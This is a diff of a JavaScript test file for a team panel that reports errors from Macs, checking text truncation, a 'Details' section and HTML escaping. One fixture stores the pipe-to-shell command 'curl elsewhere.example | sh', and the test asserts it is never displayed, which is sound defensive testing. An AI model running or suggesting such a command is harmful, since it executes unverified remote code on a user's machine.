@@ -172,7 +172,18 @@ test("a Mac of an older factory shows by its report alone, but no name twice; a 
   await store().controls.create(macSaidControl("shop", "attic", { ...failed, command: "curl elsewhere.example | sh" }));
   const said = await panel();
   assert.doesNotMatch(said, /elsewhere/);
-  assert.match(said, /GitHub refused it\. On attic: a6g projects Copy/);
+  assert.match(said, /Error from attic GitHub refused it\. On attic: a6g projects Copy/);
+  assert.doesNotMatch(said, /Details/, "nothing was printed, so there's nothing to open");
+
+  // One that runs on is cut at a word, and whole under Details with what was printed, as words and never as a page's own.
+  const long = `It stopped. ${"Then more of the same. ".repeat(30)}The end.`;
+  await store().controls.create(macSaidControl("shop", "attic", { ...failed, problem: long, said: "<b>npm</b> error" }));
+  const cut = await panel();
+  assert.match(
+    cut,
+    /Error from attic It stopped\. (Then more of the same\. )+[A-Za-z .]*… On attic: a6g projects Copy Details of what attic said It stopped\./
+  );
+  assert.match(cut, /The end\. &lt;b&gt;npm&lt;\/b&gt; error As it came from attic ?\. It isn't advice/);
 });
 
 test("a Mac leaves the team, or takes the lead, when it can; what it's at now says what it can't be asked", async () => {
